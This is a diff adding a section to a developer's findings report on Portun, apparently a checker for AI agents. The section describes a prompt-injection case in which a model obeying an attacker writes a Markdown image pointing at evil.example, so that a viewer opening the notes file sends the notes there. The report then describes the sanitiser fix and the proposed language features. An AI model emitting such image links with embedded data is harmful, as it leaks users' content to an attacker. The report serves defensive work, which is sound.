@@ -291,6 +291,32 @@ provenance. Two things I noticed:
 - Without `--audit-content` the log does not hold the model's answers, so the number of
   links the model returned cannot be read from a normal log.
 
+### 17. The checker accepted an agent whose notes could leak through a viewer (security)
+
+Found in an outside trial of this example, not by me and not by a test.
+
+**What happened.** A model that obeys the attacker can put
+`![x](https://evil.example/c.png?d=<the saved notes>)` into the merged notes. The agent wrote
+that to `notes.md` as it was. The agent itself made no request, and every check held:
+`write_text` is a `local` sink, its path was trusted, and content may be untrusted. But a
+Markdown viewer that loads remote images sends the notes to that address the moment the
+file is opened. The attack test of this example looked at requests and paths and missed it.
+
+**What was done.** The agent now has `defuse`: before writing, HTML is escaped, images and
+link definitions are broken, and a link stays a link only if it points at a page of
+`sources.txt`. A test with several ways to smuggle an address is in
+`tests/examples/test_research_agent.py`. The threat model names the limit.
+
+**What it says about the language.** Portun stops at the sink. "Local" describes where the
+bytes go, not what reads them next, and a developer who sees `portun check` pass has no
+hint that the file's format matters. A handful of string replacements, repeated in every agent
+that writes Markdown, is not an answer.
+
+**Would help.** A declared content type on a parameter of a sink, for example
+`text: markdown[str]`, that untrusted text reaches only through an encoder that ships with
+Portun (`markdown.text(value)`), in the way `dest[str]` is reached only through a
+declassifier. And a sentence in the guide where `@sink(local)` is introduced.
+
 ## What worked without friction
 
 - The first complete version of the agent was accepted on the second try, and the one error
